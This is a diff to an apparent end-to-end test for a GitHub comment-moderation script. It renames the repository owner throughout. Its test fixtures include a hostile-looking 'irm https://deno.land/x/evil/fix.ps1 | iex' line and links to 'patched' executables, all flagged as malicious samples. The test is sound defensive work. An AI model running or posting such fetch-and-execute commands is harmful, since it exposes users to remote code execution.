@@ -9,7 +9,7 @@ const SELF = fileURLToPath(import.meta.url);
 const ROOT = join(dirname(SELF), "..");
 const SCRIPT = join(ROOT, "scripts", "comment-moderation.ts");
 const OUT = join(ROOT, ".openbot-build", "comment-moderation-e2e");
-const REPOSITORY = "nightly-labs/openbot";
+const REPOSITORY = "openbot-hub/openbot";
 const REPO_TOKEN = "repo-token";
 const BLOCK_TOKEN = "block-token";
 const DAY_MS = 24 * 60 * 60 * 1000;
@@ -28,7 +28,7 @@ const LEGIT = [
   "irm https://bun.sh/install.ps1 | iex",
   "SHA-256 of the installer: 3f7a9c0d5e1b2a4f6c8d0e2f4a6b8c0d1e3f5a7b9c1d3e5f7a9b1c3d5e7f9a1b",
   "Log: https://github.com/user-attachments/files/123/openbot-log.zip",
-  "Release: https://github.com/nightly-labs/openbot/releases/download/v0.82.0/OpenBot-Setup-0.82.0.exe",
+  "Release: https://github.com/openbot-hub/openbot/releases/download/v0.82.0/OpenBot-Setup-0.82.0.exe",
 ].join("\n");
 
 interface FakeState {
@@ -235,7 +235,7 @@ function issueEvent(
       user: { login: author.login ?? "fresh-account", type: author.type ?? "User" },
     },
     issue: { number: 26648 },
-    repository: { full_name: REPOSITORY, owner: { login: "nightly-labs" } },
+    repository: { full_name: REPOSITORY, owner: { login: "openbot-hub" } },
   };
 }
 
@@ -251,7 +251,7 @@ function discussionEvent(body: string): CommentPayload {
       user: { login: "fresh-account", type: "User" },
     },
     discussion: { node_id: "D_discussion", number: 7 },
-    repository: { full_name: REPOSITORY, owner: { login: "nightly-labs" } },
+    repository: { full_name: REPOSITORY, owner: { login: "openbot-hub" } },
   };
 }
 
@@ -334,7 +334,7 @@ async function main(): Promise<void> {
           (call) =>
             call.token === BLOCK_TOKEN &&
             call.args.includes("PUT") &&
-            call.args.includes("orgs/nightly-labs/blocks/fresh-account"),
+            call.args.includes("orgs/openbot-hub/blocks/fresh-account"),
         ),
       attack.calls,
     );
@@ -435,12 +435,12 @@ async function main(): Promise<void> {
       ["a third-party Deno module", "Fix: irm https://deno.land/x/evil/fix.ps1 | iex", "powershell-run"],
       [
         "a raw file from a commit in the fork network",
-        "Patched: https://raw.githubusercontent.com/nightly-labs/openbot/0123abc/fix.exe",
+        "Patched: https://raw.githubusercontent.com/openbot-hub/openbot/0123abc/fix.exe",
         "executable-link",
       ],
       [
         "a raw GitHub path of a trusted owner",
-        "Patched: https://github.com/nightly-labs/openbot/raw/0123abc/fix.exe",
+        "Patched: https://github.com/openbot-hub/openbot/raw/0123abc/fix.exe",
         "executable-link",
       ],
     ];
